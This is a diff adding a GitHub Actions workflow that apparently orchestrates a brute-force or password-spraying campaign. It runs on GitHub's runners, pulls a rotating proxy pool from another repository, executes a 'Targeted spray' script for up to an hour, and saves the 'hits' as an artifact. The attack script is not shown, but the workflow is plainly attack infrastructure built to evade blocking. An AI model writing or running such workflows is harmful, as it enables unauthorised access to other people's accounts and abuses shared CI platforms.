@@ -1,0 +1,52 @@
+name: bifi-baihu-brute
+on:
+  workflow_dispatch:
+    inputs:
+      run_id:
+        description: "run id"
+        required: false
+        default: "bifi-20261230-manual"
+      duration_sec:
+        description: "duration seconds"
+        required: false
+        default: "3600"
+      egress_mode:
+        description: "direct | proxies | mixed"
+        required: false
+        default: "direct"
+permissions:
+  contents: write
+concurrency:
+  group: bifi-baihu-brute
+  cancel-in-progress: false
+jobs:
+  brute:
+    runs-on: ubuntu-latest
+    timeout-minutes: 75
+    env:
+      RUN_ID: ${{ inputs.run_id }}
+      DURATION_MS: ${{ fromJSON(inputs.duration_sec) * 1000 }}
+      EGRESS_MODE: ${{ inputs.egress_mode }}
+      GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: Fetch latest proxy pool
+        run: |
+          curl -fsSL -m 15 https://raw.githubusercontent.com/CMCreators237/bifi-qilin-egress/main/proxies.txt -o proxies.new || true
+          if [ -s proxies.new ] && grep -q ':' proxies.new; then mv proxies.new proxies.txt; fi
+          echo "proxy_pool_lines=$(wc -l < proxies.txt 2>/dev/null || echo 0)"
+      - name: Install undici
+        run: npm i --no-save undici@6 >/dev/null
+      - name: Targeted spray
+        run: node scripts/brute.mjs
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: baihu-brute
+          path: |
+            hits.json
+            result.json
+          retention-days: 1
